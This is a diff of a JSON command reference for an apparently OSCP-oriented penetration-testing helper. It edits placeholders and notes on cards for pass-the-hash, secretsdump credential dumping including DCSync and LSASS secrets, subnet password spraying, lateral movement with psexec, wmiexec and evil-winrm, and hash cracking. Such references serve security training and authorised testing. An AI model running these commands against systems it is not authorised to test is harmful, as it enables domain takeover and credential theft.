@@ -16633,10 +16633,9 @@
    {
     "cmd": "nxc_plus -t $DC_IP -u user -p 'password' -d domain.local",
     "explanation": "nxc_plus runs Kerberoasting, AS-REP roasting and the delegation check together from one domain credential",
-    "note": "Needs nxc_plus installed; see its own card."
+    "note": "nxc_plus is your own wrapper, not a stock Kali package — see its own card. Everything in the preferred path above is stock."
    }
-  ],
-  "install": "nxc_plus (one alternative) is not a stock Kali package - see its own card. Everything in the preferred path is stock."
+  ]
  },
  {
   "id": "v3-ad-4",
@@ -16845,12 +16844,16 @@
   "description": "NTLM hashes don't need cracking — pass them directly. If you do crack, use hashcat with rules.",
   "commands": [
    {
-    "cmd": "nxc smb $IP -u 'admin' -H '<NTLM_HASH>' -d domain.local",
-    "explanation": "Validate the hash first and cheaply. A plus marker means it authenticates; (Pwn3d!) means that account is local admin on this host"
+    "cmd": "nxc smb $IP -u user -p 'password' --local-auth",
+    "explanation": "For a hash out of a SAM dump — a LOCAL account. Set the hash as your active credential in Loot and the engine turns -p into -H for you"
    },
    {
-    "cmd": "impacket-psexec domain.local/admin@$IP -hashes :'<NTLM_HASH>'",
-    "explanation": "PsExec with the hash for a SYSTEM shell. The empty field before the colon in the -hashes argument is deliberate, not a typo"
+    "cmd": "nxc smb $IP -u user -p 'password' -d domain.local",
+    "explanation": "For a DOMAIN account hash. Using this form with a local account fails as though the hash were wrong, which is the usual confusion on this card"
+   },
+   {
+    "cmd": "impacket-psexec domain.local/user:password@$IP",
+    "explanation": "SYSTEM shell with the hash. With a hash-type credential active the engine rewrites this to -hashes :NT automatically"
    }
   ],
   "links": [
@@ -16904,8 +16907,8 @@
     "need": "target"
    }
   ],
-  "expected": "nxc prints a plus marker with the domain and account for a hash that authenticates, plus (Pwn3d!) if it is local admin, or STATUS_LOGON_FAILURE if not. psexec prints its upload and service-creation steps and leaves you at C:\\Windows\\system32>; whoami there should return nt authority\\system.",
-  "interpretation": "Only the NT half is usable. Where a tool wants the full LM:NT pair, the LM field is padding, so the empty value before the colon is correct rather than a typo. This is NTLM authentication, so it fails wherever NTLM is disabled or only Kerberos is accepted, and the symptom is an immediate rejection of a hash you know is good. The most common mix-up on this card is hash type: a 32-hex NT hash can be passed, while anything shaped like user::DOMAIN:challenge:response captured from Responder is an NTLMv2 response and can only be cracked or relayed - it will never pass. Account scope is the second trap: a local account's hash must be used with local authentication, and passing it with -d domain.local fails as though the hash were wrong. Access level differs by tool, so choose deliberately: psexec needs local admin because it writes to ADMIN$ and creates a service, and gives you SYSTEM; evil-winrm gives the user's own context and will work for a non-admin in the right group. If nxc validates the hash but psexec fails, suspect AV on the dropped service binary rather than authentication, and try another execution method on the lateral-movement card.",
+  "expected": "nxc prints a plus marker with the domain and account for a hash that authenticates, and appends (Pwn3d!) where that account is a local admin. A rejected hash gives STATUS_LOGON_FAILURE immediately.",
+  "interpretation": "Only the NT half is usable. Where a tool wants the full LM:NT pair, the LM field is padding, so the empty value before the colon is correct rather than a typo. This is NTLM authentication, so it fails wherever NTLM is disabled or only Kerberos is accepted, and the symptom is an immediate rejection of a hash you know is good. The most common mix-up on this card is hash type: a 32-hex NT hash can be passed, while anything shaped like user::DOMAIN:challenge:response captured from Responder is an NTLMv2 response and can only be cracked or relayed - it will never pass. Set the hash as the active credential in Loot rather than pasting it into the command: the substitution engine converts -p to -H for nxc and to -hashes :NT for impacket, which is what the LM:NT padding question is really about. Account scope is the second trap: a local account's hash must be used with local authentication, and passing it with -d domain.local fails as though the hash were wrong. Access level differs by tool, so choose deliberately: psexec needs local admin because it writes to ADMIN$ and creates a service, and gives you SYSTEM; evil-winrm gives the user's own context and will work for a non-admin in the right group. If nxc validates the hash but psexec fails, suspect AV on the dropped service binary rather than authentication, and try another execution method on the lateral-movement card.",
   "decision": [
    {
     "set": "done_find",
@@ -16926,7 +16929,7 @@
   ],
   "alternatives": [
    {
-    "cmd": "evil-winrm -i $IP -u 'admin' -H '<NTLM_HASH>'",
+    "cmd": "evil-winrm -i $IP -u user -H '<NTLM_HASH>'",
     "explanation": "WinRM shell with the hash, in the user's own context rather than SYSTEM",
     "note": "Needs 5985 open and the account in Remote Management Users or the local Administrators group."
    },
@@ -17048,7 +17051,7 @@
   "description": "Once you have admin on ANY AD machine, dump everything. SAM for local hashes, LSA for service account creds, cached domain creds.",
   "commands": [
    {
-    "cmd": "impacket-secretsdump domain.local/admin:password@$IP",
+    "cmd": "impacket-secretsdump domain.local/user:password@$IP",
     "explanation": "One command for all three stores: SAM hashes, cached domain credentials and LSA secrets. Start here and only narrow if it fails"
    }
   ],
@@ -17119,11 +17122,11 @@
   ],
   "alternatives": [
    {
-    "cmd": "nxc smb $IP -u admin -p password -d domain.local --sam",
+    "cmd": "nxc smb $IP -u user -p 'password' -d domain.local --sam",
     "explanation": "SAM only, through NetExec - local account NT hashes"
    },
    {
-    "cmd": "nxc smb $IP -u admin -p password -d domain.local --lsa",
+    "cmd": "nxc smb $IP -u user -p 'password' -d domain.local --lsa",
     "explanation": "LSA secrets only. This is where a service account's cleartext password turns up when one is stored"
    },
    {
@@ -17276,11 +17279,11 @@
   "description": "With credentials or hashes, move to other domain machines. PsExec = SYSTEM shell, WMI = stealthier, WinRM = cleanest. Try all three.",
   "commands": [
    {
-    "cmd": "nxc smb $SUBNET -u 'admin' -p 'password' -d domain.local",
+    "cmd": "nxc smb $SUBNET -u user -p 'password' -d domain.local",
     "explanation": "Spray the credential across the subnet first, so you execute against a host where it actually works. (Pwn3d!) marks local admin"
    },
    {
-    "cmd": "impacket-psexec domain.local/admin:password@$IP",
+    "cmd": "impacket-psexec domain.local/user:password@$IP",
     "explanation": "PsExec where the account is local admin: it writes a service binary to ADMIN$ and gives you a SYSTEM shell"
    }
   ],
@@ -17360,22 +17363,22 @@
   ],
   "alternatives": [
    {
-    "cmd": "evil-winrm -i $IP -u 'admin' -p 'password'",
+    "cmd": "evil-winrm -i $IP -u user -p 'password'",
     "explanation": "PowerShell shell over WinRM on 5985, in the user's own context",
     "note": "The one method that can work for a non-admin, if the account is in Remote Management Users. Usually the quietest option, so try it first."
    },
    {
-    "cmd": "impacket-wmiexec domain.local/admin:password@$IP",
+    "cmd": "impacket-wmiexec domain.local/user:password@$IP",
     "explanation": "Semi-interactive shell through WMI, in the user's own context rather than SYSTEM",
     "note": "Each command runs as a separate process, so there is no persistent working directory or environment."
    },
    {
-    "cmd": "impacket-smbexec domain.local/admin:password@$IP",
+    "cmd": "impacket-smbexec domain.local/user:password@$IP",
     "explanation": "Shell through a temporary service rather than an uploaded binary",
     "note": "The one to try when psexec's dropped binary gets caught by AV."
    },
    {
-    "cmd": "impacket-atexec domain.local/admin:password@$IP 'whoami'",
+    "cmd": "impacket-atexec domain.local/user:password@$IP 'whoami'",
     "explanation": "Run a single command via a scheduled task, when you want output rather than a session"
    },
    {
@@ -18210,11 +18213,11 @@
   "description": "With DA, Enterprise Admin, or DS-Replication-Get-Changes-All, you can DCSync to extract every account's NTLM hash from the DC.",
   "commands": [
    {
-    "cmd": "impacket-secretsdump domain.local/admin:password@$IP",
+    "cmd": "impacket-secretsdump domain.local/user:password@$IP",
     "explanation": "The whole job: replicate NTDS and also dump the DC's local SAM, LSA secrets and cached credentials. $IP must be the DC here — DCSync is a request to a domain controller, not to any host"
    },
    {
-    "cmd": "impacket-secretsdump domain.local/admin:password@$IP -just-dc-user Administrator",
+    "cmd": "impacket-secretsdump domain.local/user:password@$IP -just-dc-user Administrator",
     "explanation": "Pull one account instead of the whole database. Use this when the domain is large or you only need Administrator or krbtgt"
    }
   ],
@@ -18283,12 +18286,12 @@
   ],
   "alternatives": [
    {
-    "cmd": "impacket-secretsdump domain.local/admin@$IP -hashes :'<NTLM_HASH>'",
+    "cmd": "impacket-secretsdump domain.local/user@$IP -hashes :'<NTLM_HASH>'",
     "explanation": "Same DCSync driven by an NT hash instead of a password — note the leading colon, which leaves the LM half empty",
     "note": "Replace <NTLM_HASH> with the NT half only. The leading colon is required."
    },
    {
-    "cmd": "nxc smb $DC_IP -u admin -p 'password' -d domain.local --ntds",
+    "cmd": "nxc smb $DC_IP -u user -p 'password' -d domain.local --ntds",
     "explanation": "NetExec equivalent, handy because it already points at $DC_IP and formats the output for cracking",
     "note": "Needs the same replication rights. nxc will say it is dumping NTDS and then refuse if the account lacks them."
    }
@@ -18305,7 +18308,7 @@
   "description": "Golden ticket = forge any TGT using krbtgt hash (full domain access). Silver ticket = forge TGS for specific service. Useful for persistence if you lose access.",
   "commands": [
    {
-    "cmd": "impacket-lookupsid domain.local/admin:password@$IP",
+    "cmd": "impacket-lookupsid domain.local/user:password@$IP",
     "explanation": "Get the domain SID first — ticketer needs it and will not guess it. The SID is the long S-1-5-21-... prefix shared by every account it prints"
    },
    {
@@ -19340,11 +19343,11 @@
   "description": "Multiple ways to dump credentials from LSASS process memory. Try these on every compromised Windows host — cached domain creds, NTLM hashes, and Kerberos tickets.",
   "commands": [
    {
-    "cmd": "nxc smb $IP -u admin -p password -d domain.local --lsa",
+    "cmd": "nxc smb $IP -u user -p 'password' -d domain.local --lsa",
     "explanation": "Remote LSA secrets dump over SMB: service account passwords, autologon credentials and cached domain logons, without dropping anything on the host"
    },
    {
-    "cmd": "impacket-secretsdump domain.local/admin:password@$IP",
+    "cmd": "impacket-secretsdump domain.local/user:password@$IP",
     "explanation": "The fuller remote dump — local SAM, LSA secrets and cached domain credentials in one go. The usual first move once you have admin on a host"
    }
   ],
@@ -21028,7 +21031,7 @@
     "note": "A whole /24 through a single SOCKS proxy takes a long time. Narrow it to hosts you have a reason to believe exist."
    },
    {
-    "cmd": "proxychains4 evil-winrm -i 172.16.0.10 -u admin -p 'password'",
+    "cmd": "proxychains4 evil-winrm -i 172.16.0.10 -u user -p 'password'",
     "explanation": "WinRM shell on an internal host through the proxy"
    }
   ]
@@ -21297,8 +21300,9 @@
   "description": "Know the hash mode numbers. Use rules to extend wordlists. Always try rules — they dramatically improve crack rates.",
   "commands": [
    {
-    "cmd": "hashid '<hash>'",
-    "explanation": "Identify first. Running the wrong -m is the usual reason a crack 'fails' — hash-identifier does the same job interactively"
+    "cmd": "hashid2 '<HASH>'",
+    "explanation": "Identify first: hashid2 prints the -m mode, whether to crack or pass-the-hash, and a ready-to-run command. The wrong -m is the usual reason a crack 'fails'",
+    "note": "hashid2 prints coloured text — do NOT redirect it into a hash file. Use hashid2 -c '<hash>' to identify and crack in one shot; it writes the raw hash file itself."
    },
    {
     "cmd": "hashcat -m 1000 hashes.txt /usr/share/wordlists/rockyou.txt",
@@ -21397,6 +21401,14 @@
    {
     "cmd": "hashcat -m 1000 hashes.txt custom-words.txt -r /usr/share/hashcat/rules/best66.rule -r /usr/share/hashcat/rules/toggles1.rule",
     "explanation": "Crack with the scraped list and two stacked rule files. A few hundred relevant words plus heavy mutation beats rockyou on a company-flavoured password"
+   },
+   {
+    "cmd": "hashid '<hash>'",
+    "explanation": "Fallback identifier if hashid2 is not present. Confirm its guess by shape before trusting a mode"
+   },
+   {
+    "cmd": "hash-identifier",
+    "explanation": "Interactive identifier — paste the hash at its prompt. Same job as hashid, older ranking"
    }
   ],
   "links": [
@@ -22638,7 +22650,7 @@
     "note": "Read the password policy before spraying, and keep the host list strictly inside the exam's AD set."
    },
    {
-    "cmd": "certipy-ad find -u user@domain.local -p password -dc-ip $IP -vulnerable",
+    "cmd": "certipy-ad find -u user@domain.local -p 'password' -dc-ip $IP -vulnerable",
     "explanation": "Certificate-template enumeration for vulnerable templates",
     "note": "-dc-ip $IP is wrong for a domain query - put the DC address in, as $DC_IP, or this asks the wrong host and returns nothing."
    }
@@ -22683,12 +22695,12 @@
   "interpretation": "The answer in an AD set is nearly always a relationship you have collected but not queried, or a credential you have not tried in the one place it works. Re-import your collection data before re-querying: stale data from before you compromised the last host will not show the edge that now exists. Spraying is the highest-yield action, and it has two risks worth managing - lockout policy, which you should read before spraying rather than after, and scope, because a spray reaches every host you point it at. Keep it inside the exam's AD set. Watch the token in each command. Anything that queries the DOMAIN belongs against $DC_IP: LDAP, Kerberos, certificate-template enumeration and anything reading SYSVOL or NETLOGON. $IP is for host-specific work. Two of the commands here use $IP where the domain is the actual target, so substitute the DC address by hand or the query goes to the wrong host and you will read the empty result as a clean finding. Also treat these as hypotheses: a vulnerable-looking certificate template or a GPP cpassword is a lead until you have used it, and secretsdump against a host you already own is worth repeating after every new host, because cached domain credentials are how the chain continues.",
   "alternatives": [
    {
-    "cmd": "nxc smb $IP -u user -p password -M gpp_password",
+    "cmd": "nxc smb $IP -u user -p 'password' -M gpp_password",
     "explanation": "Checks SYSVOL for a Group Policy Preferences cpassword, which is old but still turns up",
     "note": "SYSVOL is a domain query: run this against $DC_IP rather than $IP."
    },
    {
-    "cmd": "impacket-secretsdump domain.local/admin:password@'<COMPROMISED_HOST>'",
+    "cmd": "impacket-secretsdump domain.local/user:password@'<COMPROMISED_HOST>'",
     "explanation": "Dump secrets from every host you have already compromised - cached domain credentials are how the chain continues",
     "note": "<COMPROMISED_HOST> is a placeholder, not a substitution token."
    },
@@ -23147,8 +23159,9 @@
   "description": "Interactive reference for every OSCP hash type: NTLM, DCC2, Net-NTLMv2, Kerberoast, AS-REP, Linux shadow, credman. Covers format identification, PtH rules, and all john/hashcat commands.",
   "commands": [
    {
-    "cmd": "hashid '<hash_value>'",
-    "explanation": "Start here: identify the format before you spend time on it. Treat the answer as a hint and confirm against the prefix table in the guides"
+    "cmd": "hashid2 '<HASH>'",
+    "explanation": "Start here: hashid2 names the format, the -m mode and whether to crack or pass. Treat the answer as a hint and confirm against the prefix table in the guides",
+    "note": "hashid2 prints coloured text — do NOT redirect it into a hash file. Use hashid2 -c '<hash>' to identify and crack in one shot; it writes the raw hash file itself."
    },
    {
     "cmd": "hashcat -m 1000 hashes.txt /usr/share/wordlists/rockyou.txt --force",
